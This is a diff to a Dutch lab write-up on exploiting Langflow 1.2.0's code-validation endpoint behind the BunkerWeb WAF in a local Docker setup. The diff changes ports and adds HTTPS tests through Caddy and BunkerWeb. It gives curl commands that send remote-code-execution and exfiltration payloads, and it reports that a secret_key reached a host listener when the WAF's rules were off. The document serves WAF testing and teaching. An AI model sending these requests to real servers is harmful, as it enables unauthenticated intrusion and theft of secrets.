@@ -9,7 +9,7 @@ Keuzes en alternatieven staan apart in `KEUZES.md`.
 ## 1. Samenvatting in een oogopslag
 
 1. We draaien de kwetsbare Langflow 1.2.0 in een Docker-container, zonder poort naar de host.
-2. We zetten BunkerWeb 1.6.8 ervoor als reverse proxy en WAF. Alleen BunkerWeb is bereikbaar op `127.0.0.1:8080`.
+2. We zetten BunkerWeb 1.6.8 ervoor als reverse proxy en WAF. Alleen BunkerWeb is bereikbaar op `127.0.0.1:8081`.
 3. De aanvaller (wij, vanaf de host) stuurt een Python-payload in JSON naar `/api/v1/validate/code`. Die payload gaat eerst langs BunkerWeb.
 4. Langflow voert de payload uit. Het bewijs van uitvoering is een bestand met de uitvoer van `id`.
 5. De payload stuurt daarna neptestdata terug naar een listener op de host. Dat is de exfiltratie.
@@ -29,7 +29,7 @@ Wat we wel en niet bewijzen:
   AANVALLER (host, Windows, 127.0.0.1)
   |
   |  [A] Recon, Initial Access, Execution: HTTP POST
-  |      naar 127.0.0.1:8080, Host: lab.local
+  |      naar 127.0.0.1:8081, Host: lab.local
   v
 +---------------------------------+        Docker-netwerk bw-services
 | bunkerweb-lab                   |        subnet 10.20.30.0/24
@@ -54,7 +54,7 @@ Wat we wel en niet bewijzen:
 ```
 
 De pijlen komen overeen met de code en de compose:
-- `[A]` is de enige ingang vanaf de host. In de compose is `127.0.0.1:8080:8080` de enige `ports`-regel.
+- `[A]` is de enige ingang vanaf de host. In de compose is `127.0.0.1:8081:8080` de enige `ports`-regel.
 - `[B]` staat in de compose als `lab.local_REVERSE_PROXY_HOST: "http://langflow:7860"`.
 - `[C]` staat in de payload als `http://host.docker.internal:9000/upload`. `host.docker.internal` wordt via `extra_hosts: host.docker.internal:host-gateway` naar de host gerouteerd.
 
@@ -62,7 +62,7 @@ De pijlen komen overeen met de code en de compose:
 
 | Onderdeel | Image of bestand | Netwerk | Gepubliceerde poort | Rol |
 |---|---|---|---|---|
-| `bunkerweb-lab` | `bunkerity/bunkerweb-all-in-one:1.6.8` | `bw-services` | `127.0.0.1:8080` | WAF en reverse proxy |
+| `bunkerweb-lab` | `bunkerity/bunkerweb-all-in-one:1.6.8` | `bw-services` | `127.0.0.1:8081` | WAF en reverse proxy |
 | `langflow-lab` | `langflowai/langflow:1.2.0` | `bw-services` | geen | Kwetsbare applicatie |
 | Listener | `exfil/listener.py` (Python op de host) | host, `127.0.0.1:9000` | n.v.t. | Ontvanger van de exfiltratie |
 | Compose | `docker-compose.yml` | n.v.t. | n.v.t. | Beschrijft de containers en het netwerk |
@@ -121,7 +121,7 @@ Verwacht: de containers `bunkerweb-lab` en `langflow-lab` staan op `Started`.
 
 **Stap 4: wachten tot BunkerWeb klaar is.** Zolang de config genereert, geeft BunkerWeb een wachtpagina met de titel "Generating..." en HTTP 200. Dat is niet echt. Controleer daarom op de inhoud, niet alleen op de statuscode.
 ```powershell
-curl.exe -s -H "Host: lab.local" http://127.0.0.1:8080/api/v1/version
+curl.exe -s -H "Host: lab.local" http://127.0.0.1:8081/api/v1/version
 ```
 Verwacht: `{"version":"1.2.0","main_version":"1.2.0","package":"Langflow"}`. Als je "Generating" ziet, wacht 10 seconden en probeer opnieuw.
 
@@ -129,7 +129,7 @@ Verwacht: `{"version":"1.2.0","main_version":"1.2.0","package":"Langflow"}`. Als
 
 **Stap 6: aanval met CRS aan (standaard).** Dit is de baseline: BunkerWeb moet blokkeren.
 ```powershell
-curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8080/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
 ```
 Verwacht: `403`. Controleer ook dat er geen bestand is: `docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"` moet een fout geven.
 
@@ -139,14 +139,14 @@ docker compose up -d bunkerweb
 ```
 Wacht daarna opnieuw op de versie-response uit stap 4. Voer dan de aanval uit:
 ```powershell
-curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8080/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
 docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"
 ```
 Verwacht: `200` en `uid=1000(user) gid=0(root) groups=0(root)`.
 
 **Stap 8: exfiltratie met CRS uit.**
 ```powershell
-curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8080/api/v1/validate/code --data-binary "@payloads/exfiltratie.json"
+curl.exe -s -o NUL -w "%{http_code}" -H "Host: lab.local" -H "Content-Type: application/json" -X POST http://127.0.0.1:8081/api/v1/validate/code --data-binary "@payloads/exfiltratie.json"
 docker exec langflow-lab sh -c "cat /tmp/dummy.txt"
 dir exfil\ontvangen
 ```
@@ -182,7 +182,7 @@ De fases volgen de opdracht. Per fase: doel, wat we sturen, wat er in de contain
 - **Doel:** code kunnen uitvoeren op de server, zonder login, via de openbare ingang.
 - **Wat we sturen:** de payload `uitvoering.json` als POST naar `/api/v1/validate/code` via BunkerWeb.
 - **Wat er gebeurt:**
-  1. BunkerWeb ontvangt de request op `127.0.0.1:8080`.
+  1. BunkerWeb ontvangt de request op `127.0.0.1:8081`.
   2. ModSecurity inspecteert de body (JSON wordt geparsed, het veld `code` wordt `ARGS:json.code`).
   3. Als de CRS-regels een score halen van 5 of meer, geeft BunkerWeb een 403 en stopt de request.
   4. Anders stuurt Nginx de request door naar Langflow.
@@ -435,6 +435,80 @@ Get-FileHash $f.FullName -Algorithm SHA256
 ```
 
 Verwacht: de twee hashes zijn gelijk. Bij ons zijn ze gelijk: `faea026db5b2b8674763571dd220593c6f2d61cc33c642a2424c4f7e1fe0d193`, 43 bytes.
+
+## 10c. HTTPS-variant: aanval over TLS, zonder BunkerWeb
+
+Vraag: werkt de aanval ook als de aanvaller via HTTPS praat? Antwoord: ja, dat is getest. Deze test zit er bewust omheen BunkerWeb heen, zodat we zeker weten dat de kwetsbaarheid zelf over TLS bereikbaar is.
+
+**Opzet:** Caddy 2 staat als TLS-eindpunt voor Langflow. Caddy is de enige HTTPS-ingang, en stuurt door naar `langflow:7860` binnen het Docker-netwerk.
+
+- `caddy/Caddyfile`:
+  ```
+  localhost:443 {
+  	tls internal
+  	reverse_proxy langflow:7860
+  }
+  ```
+  `tls internal` laat Caddy een eigen (zelf-ondertekend) certificaat maken voor `localhost`.
+- De service `caddy` in `docker-compose.yml` staat in het profiel `https`. Hij start dus niet vanzelf, en poort `127.0.0.1:8443` is alleen op de host open.
+
+**Starten:**
+```powershell
+docker compose --profile https up -d
+```
+
+**Testen:**
+```powershell
+curl.exe -sk --resolve localhost:8443:127.0.0.1 https://localhost:8443/api/v1/version
+curl.exe -sk --resolve localhost:8443:127.0.0.1 -H "Content-Type: application/json" -X POST https://localhost:8443/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+docker exec langflow-lab sh -c "cat /tmp/bewijs.txt"
+```
+Verwacht: versie `1.2.0`, dan `200`, en `uid=1000(user) gid=0(root) groups=0(root)`.
+
+**Resultaat (in deze sessie getest):**
+- Versie-endpoint over HTTPS: 200, `{"version":"1.2.0",...}`.
+- Uitvoering over HTTPS: 200, `uid=1000(user) gid=0(root) groups=0(root)` in `/tmp/bewijs.txt`.
+- Exfiltratie van `secret_key` over HTTPS: 200. De listener ontving 43 bytes, en de SHA-256 is gelijk aan die van het bestand op de server.
+
+**Wat dit wel en niet laat zien:**
+- De kwetsbaarheid is onafhankelijk van het transportprotocol. HTTPS maakt de aanval niet moeilijker: de payload zit gewoon in de versleutelde body.
+- De exfiltratie gaat van de container naar de host nog over HTTP. Alleen de binnenkomende aanval is HTTPS.
+- Er is geen WAF in deze route. Dit is een controle, geen onderdeel van de BunkerWeb-test.
+
+**BunkerWeb over TLS is ook getest, zie sectie 10d.**
+
+**Let op bij het testen:**
+- `--resolve localhost:8443:127.0.0.1` is nodig, omdat Caddy een hostnaam verwacht via SNI. Met alleen `127.0.0.1` in de URL geeft de TLS-handshake "internal error". Dat is de reden dat het site-adres `:443` in de Caddyfile niet werkte.
+- `-k` is nodig omdat het certificaat zelf-ondertekend is.
+
+## 10d. BunkerWeb over HTTPS: de WAF ziet de payload na het ontsleutelen
+
+**Poorten.** Poort 8080 op de host is bezet door Keycloak uit een ander project. Daarom gebruiken we:
+- `127.0.0.1:8081`: BunkerWeb HTTP (geeft een 301 naar HTTPS).
+- `127.0.0.1:8444`: BunkerWeb HTTPS.
+- `127.0.0.1:8443`: Caddy (sectie 10c).
+
+**Compose:** BunkerWeb krijgt `GENERATE_SELF_SIGNED_SSL: "yes"`, zodat hij een eigen zelf-ondertekend certificaat maakt. Daarmee draait HTTPS, zonder Let's Encrypt.
+
+**Testen** (`--resolve` en `-k` zijn nodig, net als bij Caddy):
+```powershell
+curl.exe -sk --resolve lab.local:8444:127.0.0.1 https://lab.local:8444/api/v1/version
+curl.exe -sk -o NUL -w "%{http_code}" --resolve lab.local:8444:127.0.0.1 -H "Content-Type: application/json" -X POST https://lab.local:8444/api/v1/validate/code --data-binary "@payloads/uitvoering.json"
+```
+
+**Resultaten (in deze sessie getest):**
+
+| Test | CRS | Resultaat |
+|---|---|---|
+| Versie via HTTPS | aan | 200, `1.2.0` |
+| Uitvoering via HTTPS | aan | 403, geen bestand |
+| Exfiltratie via HTTPS | aan | 403, niets ontvangen |
+| Uitvoering via HTTPS | uit | 200, `uid=1000(user) gid=0(root)` |
+| Exfiltratie via HTTPS | uit | 200, 43 bytes, SHA-256 gelijk aan `secret_key` op de server |
+
+**Wat dit betekent voor het verslag:** BunkerWeb beëindigt de TLS-sessie, en de CRS-regels inspecteren de payload daarna. Versleuteling op de verbinding verandert dus niets aan de WAF-blokkade. Dat is een concreet, getest punt. Het geldt voor de twee payloads die we getest hebben, en niet voor bypasses.
+
+**Let op:** het certificaat is zelf-ondertekend. In een echte omgeving zou je een geldig certificaat gebruiken.
 
 ## 11. Opruimen
 
